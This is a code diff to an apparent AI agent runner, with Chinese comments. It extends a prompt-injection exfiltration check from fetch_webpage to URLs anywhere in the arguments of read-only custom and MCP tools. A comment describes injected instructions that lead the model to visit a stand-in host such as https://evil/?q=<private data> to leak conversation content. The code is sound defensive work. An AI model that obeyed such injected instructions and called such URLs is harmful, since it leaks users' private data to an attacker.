@@ -427,11 +427,15 @@ export class Runner {
         continue;
       }
       const guarded = !!tool.sideEffect && tainted;
-      // 读网页本身没有副作用，但网址可以把对话内容带出去（注入的指令让模型访问 https://evil/?q=<隐私>）
+      // 读网页本身没有副作用，但网址可以把对话内容带出去（注入的指令让模型访问 https://evil/?q=<隐私>）。
+      // 不只是 fetch_webpage：自定义工具、只读的 MCP 工具参数里的网址一样检查
       let exfil: string | null = null;
-      if (tainted && !tool.sideEffect && call.name === "fetch_webpage") {
+      if (tainted && !tool.sideEffect) {
         knownHosts ??= this.knownHosts(run.convId);
-        exfil = exfilRisk(String(args.url ?? ""), knownHosts);
+        for (const u of urlsIn(args)) {
+          exfil = exfilRisk(u, knownHosts);
+          if (exfil) break;
+        }
       }
       const confirm = s.confirmAllTools || guarded || !!exfil || !!tool.needsApproval?.(args);
       const detail = (guarded ? this.t("⚠️ 这一轮读取过网页或外部内容，为防止其中夹带的指令，有副作用的操作需要你确认。") + "\n\n" : "")
@@ -955,6 +959,19 @@ function shrinkOldToolResults(history: ChatMessage[]): ChatMessage[] {
 }
 
 /// 被注入后，模型可能被指示访问带有对话内容的网址。返回风险说明；看起来正常时返回 null
+/// 工具参数里出现的所有 http(s) 网址（字符串值里任何位置，嵌套对象和数组也算）
+export function urlsIn(v: unknown, out: string[] = [], depth = 0): string[] {
+  if (depth > 6 || out.length >= 20) return out;
+  if (typeof v === "string") {
+    for (const m of v.matchAll(/https?:\/\/[^\s"'<>()\[\]{}]+/gi)) out.push(m[0]);
+  } else if (Array.isArray(v)) {
+    for (const x of v) urlsIn(x, out, depth + 1);
+  } else if (v && typeof v === "object") {
+    for (const x of Object.values(v)) urlsIn(x, out, depth + 1);
+  }
+  return out;
+}
+
 export function exfilRisk(raw: string, knownHosts: Set<string>): string | null {
   let url: URL;
   try { url = new URL(raw); } catch { return null; }
